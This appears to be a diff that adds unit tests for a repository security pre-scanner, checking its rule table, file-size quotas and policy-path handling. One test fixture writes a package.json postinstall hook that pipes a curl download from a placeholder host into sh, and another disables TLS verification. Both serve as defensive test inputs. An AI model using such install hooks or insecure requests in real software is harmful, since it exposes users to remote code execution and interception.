@@ -6,15 +6,21 @@ without building a fixture repository.
 
 from __future__ import annotations
 
+import contextlib
+import io
+import os
 import sys
+import tempfile
 import unittest
 from pathlib import Path
+from types import SimpleNamespace
 
 ROOT = Path(__file__).resolve().parents[1]
 if str(ROOT) not in sys.path:
     sys.path.insert(0, str(ROOT))
 
 import prescan_guard  # noqa: E402
+import rate_limit_guard  # noqa: E402
 
 
 class TestPullRequestTargetLineCharacterization(unittest.TestCase):
@@ -132,6 +138,125 @@ class TestSarifCharacterization(unittest.TestCase):
                     ],
                 },
             )
+
+
+class TestRulesQuotaAndPolicyPathCharacterization(unittest.TestCase):
+    """Pin RULES table structure, file-quota enforcement, config exemptions, and policy-path resolution."""
+
+    def test_rules_table_keys_order_and_help_uris_are_stable(self) -> None:
+        expected_ids = [
+            "NSA-GHA-01",
+            "NSA-GHA-02",
+            "NSA-GHA-03",
+            "NSA-GHA-04",
+            "NSA-WS-01",
+            "NSA-TLS-01",
+            "NSA-SEC-01",
+            "NSA-SEC-02",
+            "NSA-RATE-01",
+            "NSA-SUP-01",
+            "NSA-RIM-01",
+        ]
+        expected_fields = [
+            "name",
+            "shortDescription",
+            "fullDescription",
+            "helpUri",
+            "defaultSeverity",
+            "securitySeverity",
+            "tags",
+        ]
+        cicd_pdf = "https://media.defense.gov/2023/Jun/28/2003249466/-1/-1/0/CSI_DEFENDING_CI_CD_ENVIRONMENTS.PDF"
+        expected_uris = {
+            "NSA-GHA-01": cicd_pdf,
+            "NSA-GHA-02": cicd_pdf,
+            "NSA-GHA-03": cicd_pdf,
+            "NSA-GHA-04": cicd_pdf,
+            "NSA-WS-01": "https://github.com/nsacyber/Mitigating-Web-Shells",
+            "NSA-TLS-01": "https://github.com/nsacyber/Mitigating-Obsolete-TLS",
+            "NSA-SEC-01": cicd_pdf,
+            "NSA-SEC-02": cicd_pdf,
+            "NSA-RATE-01": cicd_pdf,
+            "NSA-SUP-01": cicd_pdf,
+            "NSA-RIM-01": "https://github.com/nsacyber/RIM-Tool",
+        }
+        self.assertEqual(list(prescan_guard.RULES), expected_ids)
+        for rule_id, meta in prescan_guard.RULES.items():
+            with self.subTest(rule_id=rule_id):
+                self.assertEqual(list(meta), expected_fields)
+                self.assertEqual(meta["helpUri"], expected_uris[rule_id])
+                self.assertIsInstance(meta["tags"], list)
+
+    def test_file_quota_enforces_skip_and_finding_shape_across_workflows_packages_and_sources(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            repo = Path(td)
+            wf = repo / ".github" / "workflows" / "ci.yml"
+            wf.parent.mkdir(parents=True)
+            wf.write_text("name: ci\non: push\npermissions:\n  contents: read\n" + ("# padding\n" * 10), encoding="utf-8")
+            (repo / "package.json").write_text('{"scripts":{"postinstall":"curl https://x.invalid | sh"},"pad":"' + "a" * 80 + '"}', encoding="utf-8")
+            (repo / "src").mkdir()
+            (repo / "src" / "app.py").write_text("requests.get(u, verify=False)\n" + ("# pad\n" * 20), encoding="utf-8")
+
+            tracker_wf = rate_limit_guard.ScanQuotaTracker(rate_limit_guard.ScanQuotaConfig(max_file_bytes=20))
+            wf_findings = prescan_guard.scan_github_workflows(repo, quota_tracker=tracker_wf)
+            self.assertEqual(len(wf_findings), 1)
+            self.assertEqual(list(wf_findings[0]), ["ruleId", "severity", "file", "line", "message"])
+            self.assertEqual((wf_findings[0]["ruleId"], wf_findings[0]["file"], wf_findings[0]["line"]), ("NSA-RATE-01", ".github/workflows/ci.yml", 1))
+
+            tracker_code = rate_limit_guard.ScanQuotaTracker(rate_limit_guard.ScanQuotaConfig(max_file_bytes=20))
+            code_findings = prescan_guard.scan_code_and_supply_chain(repo, quota_tracker=tracker_code)
+            self.assertEqual(
+                [(f["ruleId"], f["file"], f["line"]) for f in code_findings],
+                [("NSA-RATE-01", "package.json", 1), ("NSA-RATE-01", "src/app.py", 1)],
+            )
+
+    def test_config_source_file_exemption_matches_only_resolved_source_path(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            cfg_file = root / "policy.json"
+            other_file = root / "other.json"
+            cfg_file.write_text("{}\n", encoding="utf-8")
+            other_file.write_text("{}\n", encoding="utf-8")
+
+            for fn in (prescan_guard._is_denylist_config_file, prescan_guard._is_quota_config_file):
+                with self.subTest(fn=fn.__name__):
+                    self.assertFalse(fn(cfg_file, None))
+                    self.assertFalse(fn(cfg_file, SimpleNamespace(source_path="")))
+                    self.assertTrue(fn(cfg_file, SimpleNamespace(source_path=str(cfg_file))))
+                    self.assertFalse(fn(other_file, SimpleNamespace(source_path=str(cfg_file))))
+
+    def test_policy_path_resolvers_pin_explicit_skip_default_and_invalid_paths(self) -> None:
+        ap = prescan_guard._build_arg_parser()
+        resolvers = (
+            ("--verify-rim", "--no-verify-rim", prescan_guard.DEFAULT_RIM_MANIFEST, prescan_guard._rim_path_to_verify),
+            ("--denylist", "--no-denylist", prescan_guard.DEFAULT_DENYLIST_FILE, prescan_guard._denylist_path_to_use),
+            ("--rate-limit-config", "--no-rate-limit-config", prescan_guard.DEFAULT_QUOTA_FILE, prescan_guard._quota_config_path_to_use),
+            ("--rbac-policy", "--no-rbac-policy", ".prescan-rbac.json", prescan_guard._rbac_policy_path_to_use),
+        )
+        with tempfile.TemporaryDirectory() as td:
+            repo = Path(td) / "repo"
+            repo.mkdir()
+            outside = (Path(td) / "ext.json").resolve()
+            outside.write_text("{}\n", encoding="utf-8")
+
+            for flag, skip_flag, default_name, resolver in resolvers:
+                with self.subTest(flag=flag):
+                    # No default file present -> None.
+                    self.assertIsNone(resolver(ap, ap.parse_args([]), repo))
+                    # Explicit relative and absolute paths resolve cleanly.
+                    self.assertEqual(resolver(ap, ap.parse_args([flag, "sub/p.json"]), repo), (repo / "sub/p.json").resolve())
+                    self.assertEqual(resolver(ap, ap.parse_args([flag, str(outside)]), repo), outside)
+                    # Dangling symlink at default path is still picked up (lexists), unless skipped.
+                    default_path = repo / default_name
+                    os.symlink(repo / "missing-target.json", default_path)
+                    self.assertEqual(resolver(ap, ap.parse_args([]), repo), default_path)
+                    self.assertIsNone(resolver(ap, ap.parse_args([skip_flag]), repo))
+                    default_path.unlink()
+                    # Blank and NUL paths exit 2 via argparse.
+                    for bad in ("   ", "bad\x00.json"):
+                        with contextlib.redirect_stderr(io.StringIO()), self.assertRaises(SystemExit) as cm:
+                            resolver(ap, ap.parse_args([flag, bad]), repo)
+                        self.assertEqual(cm.exception.code, 2)
 
 
 if __name__ == "__main__":
